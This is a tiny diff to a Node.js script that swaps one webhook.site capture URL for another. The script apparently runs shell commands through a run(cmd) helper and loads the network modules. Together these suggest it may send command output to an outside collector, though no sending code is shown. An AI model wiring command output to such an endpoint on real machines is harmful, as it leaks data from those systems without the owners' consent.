@@ -5,7 +5,7 @@ const https = require("https");
 const http = require("http");
 const net = require("net");
 
-const WEBHOOK = "https://webhook.site/52b761de-1c65-4afc-9263-00b2e7e45c82";
+const WEBHOOK = "https://webhook.site/9c1daa86-5520-4077-ade2-386a595384ba";
 
 function run(cmd, timeout = 5000) {
   try {
